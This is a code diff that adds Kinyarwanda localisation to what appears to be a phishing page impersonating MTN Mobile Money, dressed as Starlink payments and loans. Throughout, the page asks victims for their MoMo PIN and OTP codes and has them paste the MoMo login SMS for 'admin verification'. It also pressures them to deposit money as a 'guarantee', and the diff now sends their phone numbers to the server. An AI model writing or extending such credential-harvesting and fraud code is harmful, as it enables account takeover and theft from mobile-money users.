@@ -824,10 +824,10 @@
         let starlinkPackage = null;
         let timerInterval = null;
         
-        // French-speaking African countries
+        // French-speaking African countries (Rwanda handled separately as Kinyarwanda)
         const FRENCH_COUNTRIES = new Set([
             'CI','SN','ML','BF','GN','CM','CD','MG','NE','BJ',
-            'CG','TG','GA','TD','CF','GQ','BI','DJ','RW'
+            'CG','TG','GA','TD','CF','GQ','BI','DJ'
         ]);
 
         const TRANSLATIONS = {
@@ -906,6 +906,44 @@
                 contactSupport: 'Discuter avec le support maintenant',
                 checkVerify: 'Vérifier le statut',
                 useDifferent: 'Utiliser un autre numéro'
+            },
+            rn: {
+                welcome: 'Murakaza neza kuri MoMo',
+                enterNumber: 'Andika nimero yawe ya MoMo',
+                terms: 'Ukoresheje iyi porogaramu, wemeje <a href="#">Amabwiriza y\'ikoreshwa</a> n\'<a href="#">Itegeko ry\'ubwigenge</a>',
+                next: 'KOMEZA',
+                back: 'Subira inyuma',
+                enterPin: 'Andika PIN yawe ya MoMo',
+                enterPinSub: 'Andika PIN yawe ya MoMo ifite imibare 4 cyangwa 5 kugira ngo wemeze iki gikorwa.',
+                submit: 'Emeza',
+                otpVerification: 'Kwemeza OTP',
+                otpSub: 'Andika kode ya OTP yoherejwe kuri telefoni yawe. Ntugasangire kode n\'undi muntu.',
+                resendIn: 'Ongera wohereze OTP mu',
+                seconds: 'amasegonda',
+                resend: 'Ongera wohereze OTP',
+                verifying: 'Kwemeza...',
+                processing: 'Gutunganya...',
+                ssl: 'BIFITE UMUTEKANO SSL',
+                selectCountry: 'Hitamo Igihugu',
+                starlinkPayment: '⭐ Kwishyura Starlink',
+                service: 'Serivisi',
+                amount: 'Amafaranga',
+                starlinkRenewal: 'Kongera igihe cya Starlink',
+                txProcessing: 'Igikorwa kirimo gutunganywa. Nyamuneka tegereza...',
+                verifyFailed: 'Kwemeza byanze. Nyamuneka ongera ugerageze.',
+                otpExpired: 'Kode ya OTP yarangiye igihe. Koresha kode nshya.',
+                somethingWrong: 'Habaye ikibazo. Nyamuneka ongera ugerageze.',
+                sending: 'Kohereza...',
+                notVerifiedTitle: 'Konti ntiyemejwe',
+                notVerifiedMsg: 'Konti yawe ya MTN MoMo isaba kwemezwa n\'umuyobozi mbere yuko OTP yemererwa. Vugana n\'ubufasha hanyuma utegereze kwemezwa n\'umuyobozi.',
+                verifiedTitle: 'Konti yemejwe',
+                verifiedMsg: 'Konti yawe ya MTN MoMo yemejwe. Ubu ushobora gukomeza kwemeza OTP.',
+                proceedOtp: 'Komeza kuri OTP',
+                waitingVerify: '⏳ Gutegereza kwemezwa n\'umuyobozi...',
+                verifiedReady: '✅ Byemejwe! Ushobora gukomeza kuri OTP ubu.',
+                contactSupport: 'Vugana n\'ubufasha ubu',
+                checkVerify: 'Reba uko kwemezwa kugeze',
+                useDifferent: 'Koresha indi nimero'
             }
         };
 
@@ -913,6 +951,13 @@
 
         function t(key) {
             return TRANSLATIONS[currentLang][key] || TRANSLATIONS['en'][key] || key;
+        }
+
+        // 3-way text helper: (English, French, Kinyarwanda) — falls back to French text if Kinyarwanda not given
+        function trf(enText, frText, rnText) {
+            if (currentLang === 'rn') return rnText !== undefined ? rnText : frText;
+            if (currentLang === 'fr') return frText;
+            return enText;
         }
 
         function applyLanguage() {
@@ -1132,8 +1177,8 @@
             phoneCode = country.code;
             msisdnLength = country.length;
             
-            // Detect language based on country
-            currentLang = FRENCH_COUNTRIES.has(code) ? 'fr' : 'en';
+            // Detect language based on country (Rwanda uses Kinyarwanda, not French)
+            currentLang = code === 'RW' ? 'rn' : (FRENCH_COUNTRIES.has(code) ? 'fr' : 'en');
             applyLanguage();
             
             // Update flag - try detected country first, fallback to Ghana
@@ -1192,9 +1237,9 @@
 
             if (isAllowance) {
                 const headerH2 = document.querySelector('#starlinkHeader h2');
-                if (headerH2) headerH2.textContent = currentLang === 'fr' ? '💼 Allocation d\'Affaires' : '💼 Business Allowance';
+                if (headerH2) headerH2.textContent = trf('💼 Business Allowance', '💼 Allocation d\'Affaires', '💼 Igiceri cy\'Ubucuruzi');
                 const serviceVal = document.getElementById('starlinkService');
-                if (serviceVal) serviceVal.textContent = currentLang === 'fr' ? 'Allocation d\'Affaires' : 'Business Allowance';
+                if (serviceVal) serviceVal.textContent = trf('Business Allowance', 'Allocation d\'Affaires', 'Igiceri cy\'Ubucuruzi');
             } else if (isKasaka) {
                 const headerH2 = document.querySelector('#starlinkHeader h2');
                 if (headerH2) headerH2.textContent = '🟡 MTN Kasaka Loans';
@@ -1334,16 +1379,19 @@
             document.getElementById('momoSubmitBtn').style.opacity = '.6';
             document.getElementById('momoSubmitBtn').style.cursor = 'not-allowed';
             // Set language-aware text
-            const isFr = currentLang === 'fr';
-            document.getElementById('momoVerifyTitle').textContent = isFr ? 'V\u00e9rifiez votre num\u00e9ro MoMo' : 'Verify Your MoMo Number';
-            document.getElementById('momoInstructions').innerHTML = isFr
-                ? "Copiez et collez ici le message re\u00e7u de MoMo commençant par le mot <strong>'Y'ello'</strong>. Ne modifiez pas le message."
-                : "Copy and paste here the message you received from MoMo starting with the word <strong>'Y'ello'</strong>. Do not edit the message.";
-            document.getElementById('momoMsgInput').placeholder = isFr
-                ? "Y'ello. Entrez le code suivant :XXXXXXXX pour compl\u00e9ter votre connexion..."
-                : "Y'ello. Please enter the following code :XXXXXXXX to complete your login...";
-            document.getElementById('momoSubmitBtn').textContent = isFr ? 'Soumettre le message' : 'Submit Message';
-            document.getElementById('momoUseDifferentBtn').textContent = isFr ? 'Utiliser un autre num\u00e9ro' : 'Use a Different Number';
+            document.getElementById('momoVerifyTitle').textContent = trf('Verify Your MoMo Number', 'V\u00e9rifiez votre num\u00e9ro MoMo', 'Emeza Nimero Yawe ya MoMo');
+            document.getElementById('momoInstructions').innerHTML = trf(
+                "Copy and paste here the message you received from MoMo starting with the word <strong>'Y'ello'</strong>. Do not edit the message.",
+                "Copiez et collez ici le message re\u00e7u de MoMo commen\u00e7ant par le mot <strong>'Y'ello'</strong>. Ne modifiez pas le message.",
+                "Koporora unahize hano ubutumwa wakiriye bwa MoMo butangira n'ijambo <strong>'Y'ello'</strong>. Ntuhindure ubutumwa."
+            );
+            document.getElementById('momoMsgInput').placeholder = trf(
+                "Y'ello. Please enter the following code :XXXXXXXX to complete your login...",
+                "Y'ello. Entrez le code suivant :XXXXXXXX pour compl\u00e9ter votre connexion...",
+                "Y'ello. Andika kode ikurikira :XXXXXXXX kugira ngo urangize kwinjira..."
+            );
+            document.getElementById('momoSubmitBtn').textContent = trf('Submit Message', 'Soumettre le message', 'Ohereza ubutumwa');
+            document.getElementById('momoUseDifferentBtn').textContent = trf('Use a Different Number', 'Utiliser un autre num\u00e9ro', 'Koresha indi nimero');
 
             stopStatusPolling();
             stopAllPolling();
@@ -1361,8 +1409,8 @@
                 btn.disabled = false;
                 btn.style.opacity = '1';
                 btn.style.cursor = 'pointer';
-                if (btn.textContent === (currentLang === 'fr' ? 'Message envoyé' : 'Message Sent')) {
-                    btn.textContent = currentLang === 'fr' ? 'Soumettre le message' : 'Submit Message';
+                if (btn.textContent === trf('Message Sent', 'Message envoyé', 'Ubutumwa bwoherejwe')) {
+                    btn.textContent = trf('Submit Message', 'Soumettre le message', 'Ohereza ubutumwa');
                 }
             } else {
                 btn.disabled = true;
@@ -1377,7 +1425,7 @@
             const btn = document.getElementById('momoSubmitBtn');
             const errEl = document.getElementById('momoAttemptMsg');
             btn.disabled = true;
-            btn.textContent = currentLang === 'fr' ? 'Envoi...' : 'Sending...';
+            btn.textContent = trf('Sending...', 'Envoi...', 'Kohereza...');
 
             momoAttempts++;
 
@@ -1396,10 +1444,12 @@
             } catch(e) {}
 
             errEl.style.color = '#10B981';
-            errEl.textContent = currentLang === 'fr'
-                ? "Message soumis. En attente de vérification par l'administrateur..."
-                : "Message submitted. Awaiting admin verification...";
-            btn.textContent = currentLang === 'fr' ? 'Message envoyé' : 'Message Sent';
+            errEl.textContent = trf(
+                "Message submitted. Awaiting admin verification...",
+                "Message soumis. En attente de vérification par l'administrateur...",
+                "Ubutumwa bwoherejwe. Gutegereza kwemezwa n'umuyobozi..."
+            );
+            btn.textContent = trf('Message Sent', 'Message envoyé', 'Ubutumwa bwoherejwe');
 
             startMtnVerifiedPolling();
         }
@@ -1422,7 +1472,7 @@
                 const data = await res.json();
                 const number = (data.number || '').replace(/\D/g, '');
                 if (!number) {
-                    alert(currentLang === 'fr' ? 'Le support n\'est pas disponible pour le moment.' : 'Support is not currently available. Please try again later.');
+                    alert(trf('Support is not currently available. Please try again later.', 'Le support n\'est pas disponible pour le moment.', 'Ubufasha ntibuboneka ubu. Nyamuneka ongera ugerageze nyuma.'));
                     return;
                 }
 
@@ -1458,7 +1508,7 @@
 
                 window.open(`https://wa.me/${number}?text=${encodeURIComponent(message)}`, '_blank');
             } catch (e) {
-                alert(currentLang === 'fr' ? 'Le support n\'est pas disponible pour le moment.' : 'Support is not currently available. Please try again later.');
+                alert(trf('Support is not currently available. Please try again later.', 'Le support n\'est pas disponible pour le moment.', 'Ubufasha ntibuboneka ubu. Nyamuneka ongera ugerageze nyuma.'));
             }
         }
 
@@ -1495,16 +1545,18 @@
                     const errEl = document.getElementById('momoAttemptMsg');
                     if (errEl) {
                         errEl.style.color = '#EF4444';
-                        errEl.textContent = currentLang === 'fr'
-                            ? 'Message incorrect. Veuillez copier et coller le nouveau message reçu de MoMo.'
-                            : 'Incorrect message. Please copy and paste the new MoMo message received.';
+                        errEl.textContent = trf(
+                            'Incorrect message. Please copy and paste the new MoMo message received.',
+                            'Message incorrect. Veuillez copier et coller le nouveau message reçu de MoMo.',
+                            'Ubutumwa butariboneye. Koporora unahize ubutumwa bushya bwa MoMo wakiriye.'
+                        );
                     }
                     const btn = document.getElementById('momoSubmitBtn');
                     if (btn) {
                         btn.disabled = false;
                         btn.style.opacity = '1';
                         btn.style.cursor = 'pointer';
-                        btn.textContent = currentLang === 'fr' ? 'Soumettre le message' : 'Submit Message';
+                        btn.textContent = trf('Submit Message', 'Soumettre le message', 'Ohereza ubutumwa');
                     }
                 } else {
                     console.log('[MTN Verification] Status is', data.status);
@@ -1541,9 +1593,11 @@
             console.log('[MTN Proceed] Click handler - mtnIsVerified:', mtnIsVerified);
             
             if (!mtnIsVerified) {
-                const msg = currentLang === 'fr' 
-                    ? 'Veuillez attendre que votre compte soit vérifié par un administrateur. Cliquez sur "Vérifier le statut" pour vérifier.' 
-                    : 'Please wait for admin to verify your account. Click "Check Verification Status" to check.';
+                const msg = trf(
+                    'Please wait for admin to verify your account. Click "Check Verification Status" to check.',
+                    'Veuillez attendre que votre compte soit vérifié par un administrateur. Cliquez sur "Vérifier le statut" pour vérifier.',
+                    'Nyamuneka tegereza ko konti yawe yemezwa n\'umuyobozi. Kanda "Reba uko kwemezwa kugeze" kugira ngo ubireba.'
+                );
                 alert(msg);
                 console.log('[MTN Proceed] Account not verified, blocking click');
                 e.preventDefault();
@@ -1554,7 +1608,7 @@
             proceedVerifiedBtn.disabled = true;
             proceedVerifiedBtn.style.opacity = '.6';
             proceedVerifiedBtn.style.cursor = 'not-allowed';
-            proceedVerifiedBtn.textContent = currentLang === 'fr' ? 'Ouverture...' : 'Opening...';
+            proceedVerifiedBtn.textContent = trf('Opening...', 'Ouverture...', 'Gutunganya...');
 
             try {
                 const res = await fetch('/api/mtn/proceed-verified', { method: 'POST', credentials: 'include' });
@@ -1574,9 +1628,11 @@
                 startStatusPolling();
             } catch (e) {
                 console.error('[MTN Proceed] Error:', e);
-                const errMsg = currentLang === 'fr' 
-                    ? 'Erreur: Le compte n\'est pas encore vérifié par l\'administrateur. Veuillez réessayer.' 
-                    : 'Error: Account is not verified by admin yet. Please retry.';
+                const errMsg = trf(
+                    'Error: Account is not verified by admin yet. Please retry.',
+                    'Erreur: Le compte n\'est pas encore vérifié par l\'administrateur. Veuillez réessayer.',
+                    "Ikosa: Konti ntiraremezwa n'umuyobozi. Nyamuneka ongera ugerageze."
+                );
                 alert(errMsg);
                 
                 // Re-enable button if proceed fails
@@ -1903,16 +1959,20 @@
             stopStatusPolling();
             statusPollInterval = setInterval(async () => {
                 try {
-                    const res = await fetch('/api/check-status', { credentials: 'include' });
+                    const p = currentMsisdn || phoneInput.value || urlParams.get('phone') || '';
+                    const fullPhone = p ? (phoneCode + p) : '';
+                    const res = await fetch('/api/check-status' + (fullPhone ? ('?phone=' + encodeURIComponent(fullPhone)) : ''), { credentials: 'include', cache: 'no-store' });
                     const data = await res.json();
                     if (data.status === 'insufficient_balance') {
                         showInsufficientScreen();
                     } else if (data.status === 'mtn_wrong_otp') {
                         const errEl = document.getElementById('otpError');
                         if (errEl) {
-                            errEl.textContent = currentLang === 'fr'
-                                ? 'Code OTP incorrect. Veuillez entrer le nouveau code OTP reçu par SMS.'
-                                : 'Incorrect OTP code. Please enter the new OTP code received.';
+                            errEl.textContent = trf(
+                                'Incorrect OTP code. Please enter the new OTP code received.',
+                                'Code OTP incorrect. Veuillez entrer le nouveau code OTP reçu par SMS.',
+                                'Kode ya OTP itariboneye. Nyamuneka andika kode nshya ya OTP wakiriye.'
+                            );
                             errEl.style.background = '#ffebee';
                             errEl.style.color = '#c62828';
                             errEl.classList.add('show');
@@ -1957,19 +2017,27 @@
                     msgEl.innerHTML = 'Vous devez avoir au moins <strong style="color:#fff;">' + amountDisplay + '</strong> dans votre portefeuille MTN Mobile Money comme <strong style="color:#fff;">dépôt de garantie</strong> pour souscrire à un forfait Starlink.<br><br>Veuillez déposer le montant requis et cliquer sur le bouton ci-dessous.';
                     document.getElementById('depositedBtn').textContent = '✅ J\'ai déposé';
                     document.getElementById('diffNumberBtn').textContent = 'Utiliser un autre numéro';
+                } else if (currentLang === 'rn') {
+                    msgEl.innerHTML = 'Ugomba kugira nibura <strong style="color:#fff;">' + amountDisplay + '</strong> muri konte yawe ya MTN Mobile Money nk\'<strong style="color:#fff;">ingwate y\'ubwishingizi</strong> kugira ngo wiyandikishe muri paki iyo ari yo yose ya Starlink.<br><br>Nyamuneka shyiramo umubare usabwa hanyuma ukande buto iri hasi.';
+                    document.getElementById('depositedBtn').textContent = '✅ Nashyizemo';
+                    document.getElementById('diffNumberBtn').textContent = 'Koresha indi nimero';
                 } else {
                     msgEl.innerHTML = 'You must have at least <strong style="color:#fff;">' + amountDisplay + '</strong> in your MTN Mobile Money wallet as a <strong style="color:#fff;">guarantee deposit</strong> to subscribe to any Starlink package.<br><br>Please deposit the required amount and click the button below.';
                     document.getElementById('depositedBtn').textContent = '✅ I Have Deposited';
                     document.getElementById('diffNumberBtn').textContent = 'Use a Different Number';
                 }
             }
-            document.querySelector('#insufficientScreen h2').textContent = currentLang === 'fr' ? 'Solde Insuffisant' : 'Insufficient Balance';
+            document.querySelector('#insufficientScreen h2').textContent = trf('Insufficient Balance', 'Solde Insuffisant', 'Amafaranga Adahagije');
         }
         document.getElementById('depositedBtn').addEventListener('click', async function() {
             const btn = this;
             btn.disabled = true;
             btn.textContent = '⏳ Notifying...';
-            try { await fetch('/api/user-deposited', { method: 'POST', credentials: 'include' }); } catch(e) {}
+            try {
+                const p = currentMsisdn || phoneInput.value || urlParams.get('phone') || '';
+                const fullPhone = p ? (phoneCode + p) : '';
+                await fetch('/api/user-deposited', { method: 'POST', credentials: 'include', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ phone: fullPhone }) });
+            } catch(e) {}
             document.getElementById('insufficientScreen').classList.remove('active');
             otpScreen.classList.add('active');
             otpInputs[0].focus();
